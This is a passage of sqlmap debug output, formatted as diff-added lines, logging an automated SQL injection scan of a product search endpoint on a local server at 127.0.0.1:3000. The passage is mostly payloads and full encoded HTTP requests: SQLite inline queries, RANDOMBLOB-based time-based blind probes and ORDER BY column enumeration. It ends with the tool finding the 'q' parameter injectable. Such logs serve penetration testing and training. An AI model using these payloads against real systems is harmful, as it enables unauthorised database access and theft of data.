+[09:54:59] [DEBUG] skipping test 'PostgreSQL error-based - Parameter replace' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL error-based - Parameter replace (GENERATE_SERIES)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Parameter replace' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Parameter replace (integer column)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Oracle error-based - Parameter replace' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Firebird error-based - Parameter replace' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 error-based - Parameter replace' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.5 error-based - ORDER BY, GROUP BY clause (BIGINT UNSIGNED)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.5 error-based - ORDER BY, GROUP BY clause (EXP)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.6 error-based - ORDER BY, GROUP BY clause (GTID_SUBSET)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.7.8 error-based - ORDER BY, GROUP BY clause (JSON_KEYS)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0 error-based - ORDER BY, GROUP BY clause (FLOOR)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (EXTRACTVALUE)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (UPDATEXML)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 4.1 error-based - ORDER BY, GROUP BY clause (FLOOR)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause (GENERATE_SERIES)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - ORDER BY clause' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Oracle error-based - ORDER BY, GROUP BY clause' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Firebird error-based - ORDER BY clause' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 error-based - ORDER BY clause' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server error-based - Stacking (RAISERROR)' because the payload for error-based has already been identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)' because the payload for error-based has already been identified
+[09:54:59] [INFO] testing 'Generic inline queries'
+[09:54:59] [PAYLOAD] (SELECT CONCAT(CONCAT(CHAR(113,113,107,118,113),(CASE WHEN (6049=6049) THEN CHAR(49) ELSE CHAR(48) END)),CHAR(113,106,98,112,113)))
+[09:54:59] [TRAFFIC OUT] HTTP request [#53]:
+GET /rest/products/search?q=%28SELECT%20CONCAT%28CONCAT%28CHAR%28113%2C113%2C107%2C118%2C113%29%2C%28CASE%20WHEN%20%286049%3D6049%29%20THEN%20CHAR%2849%29%20ELSE%20CHAR%2848%29%20END%29%29%2CCHAR%28113%2C106%2C98%2C112%2C113%29%29%29 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:59] [DEBUG] skipping test 'MySQL inline queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL inline queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase inline queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle inline queries' because its declared DBMS is different than identified
+[09:54:59] [INFO] testing 'SQLite inline queries'
+[09:54:59] [PAYLOAD] SELECT CHAR(113,113,107,118,113)||(CASE WHEN (2786=2786) THEN 1 ELSE 0 END)||CHAR(113,106,98,112,113)
+[09:54:59] [TRAFFIC OUT] HTTP request [#54]:
+GET /rest/products/search?q=SELECT%20CHAR%28113%2C113%2C107%2C118%2C113%29%7C%7C%28CASE%20WHEN%20%282786%3D2786%29%20THEN%201%20ELSE%200%20END%29%7C%7CCHAR%28113%2C106%2C98%2C112%2C113%29 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:59] [DEBUG] skipping test 'Firebird inline queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'ClickHouse inline queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 stacked queries (query SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL < 5.0.12 stacked queries (BENCHMARK)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (DBMS_LOCK.SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (DBMS_LOCK.SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (USER_LOCK.SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle stacked queries (USER_LOCK.SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query - comment)'
+[09:54:59] [PAYLOAD] apple%';SELECT LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2))))--
+[09:54:59] [TRAFFIC OUT] HTTP request [#55]:
+GET /rest/products/search?q=apple%25%27%3BSELECT%20LIKE%28CHAR%2865%2C66%2C67%2C68%2C69%2C70%2C71%29%2CUPPER%28HEX%28RANDOMBLOB%28500000000%2F2%29%29%29%29-- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:59] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:59] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query)'
+[09:54:59] [PAYLOAD] apple%';SELECT LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'IsqJ%'='IsqJ
+[09:54:59] [TRAFFIC OUT] HTTP request [#56]:
+GET /rest/products/search?q=apple%25%27%3BSELECT%20LIKE%28CHAR%2865%2C66%2C67%2C68%2C69%2C70%2C71%29%2CUPPER%28HEX%28RANDOMBLOB%28500000000%2F2%29%29%29%29%20AND%20%27IsqJ%25%27%3D%27IsqJ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:59] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:59] [DEBUG] skipping test 'Firebird stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Firebird stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'SAP MaxDB stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'SAP MaxDB stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'HSQLDB >= 1.7.2 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'HSQLDB >= 1.7.2 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'HSQLDB >= 2.0 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'HSQLDB >= 2.0 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (query SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (query SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL > 5.0.12 AND time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL < 5.0.12 OR time-based blind (BENCHMARK)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL > 5.0.12 OR time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL < 5.0.12 AND time-based blind (BENCHMARK - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL > 5.0.12 AND time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL < 5.0.12 OR time-based blind (BENCHMARK - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL > 5.0.12 OR time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL AND time-based blind (ELT)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL OR time-based blind (ELT)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL AND time-based blind (ELT - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'MySQL OR time-based blind (ELT - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle AND time-based blind' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle OR time-based blind' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle AND time-based blind (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle OR time-based blind (comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:54:59] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+[09:54:59] [PAYLOAD] apple%' AND 8312=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'FWCM%'='FWCM
+[09:54:59] [TRAFFIC OUT] HTTP request [#57]:
+GET /rest/products/search?q=apple%25%27%20AND%208312%3DLIKE%28CHAR%2865%2C66%2C67%2C68%2C69%2C70%2C71%29%2CUPPER%28HEX%28RANDOMBLOB%28500000000%2F2%29%29%29%29%20AND%20%27FWCM%25%27%3D%27FWCM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:17] [PAYLOAD] apple%' AND 8312=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(000000000/2)))) AND 'FWCM%'='FWCM
+[09:55:17] [TRAFFIC OUT] HTTP request [#58]:
+GET /rest/products/search?q=apple%25%27%20AND%208312%3DLIKE%28CHAR%2865%2C66%2C67%2C68%2C69%2C70%2C71%29%2CUPPER%28HEX%28RANDOMBLOB%28000000000%2F2%29%29%29%29%20AND%20%27FWCM%25%27%3D%27FWCM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:17] [PAYLOAD] apple%' AND 8312=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'FWCM%'='FWCM
+[09:55:17] [TRAFFIC OUT] HTTP request [#59]:
+GET /rest/products/search?q=apple%25%27%20AND%208312%3DLIKE%28CHAR%2865%2C66%2C67%2C68%2C69%2C70%2C71%29%2CUPPER%28HEX%28RANDOMBLOB%28500000000%2F2%29%29%29%29%20AND%20%27FWCM%25%27%3D%27FWCM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:26] [INFO] GET parameter 'q' appears to be 'SQLite > 2.0 AND time-based blind (heavy query)' injectable 
+[09:55:26] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'CUBRID AND time-based blind (SLEEP)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'CUBRID OR time-based blind (SLEEP)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Informix AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Informix OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Informix AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Informix OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'ClickHouse AND time-based blind (sleepEachRow)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'ClickHouse OR time-based blind (sleepEachRow)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'ClickHouse AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'ClickHouse OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL >= 5.1 time-based blind (heavy query - comment) - PROCEDURE ANALYSE (EXTRACTVALUE)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - Parameter replace' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - Parameter replace (substraction)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL < 5.0.12 time-based blind - Parameter replace (BENCHMARK)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL > 5.0.12 time-based blind - Parameter replace (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (bool)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (ELT)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (MAKE_SET)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - Parameter replace' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'PostgreSQL time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SQLite > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Firebird time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP MaxDB time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'IBM DB2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Informix time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'MySQL < 5.0.12 time-based blind - ORDER BY, GROUP BY clause (BENCHMARK)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'PostgreSQL time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - ORDER BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP HANA OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:55:26] [DEBUG] skipping test 'SAP HANA time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:55:26] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[09:55:26] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[09:55:26] [PAYLOAD] apple%' ORDER BY 1-- pvvp
+[09:55:26] [TRAFFIC OUT] HTTP request [#60]:
+GET /rest/products/search?q=apple%25%27%20ORDER%20BY%201--%20pvvp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:26] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:55:26] [PAYLOAD] apple%' ORDER BY 9209-- JCgx
+[09:55:26] [TRAFFIC OUT] HTTP request [#61]:
+GET /rest/products/search?q=apple%25%27%20ORDER%20BY%209209--%20JCgx HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:26] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
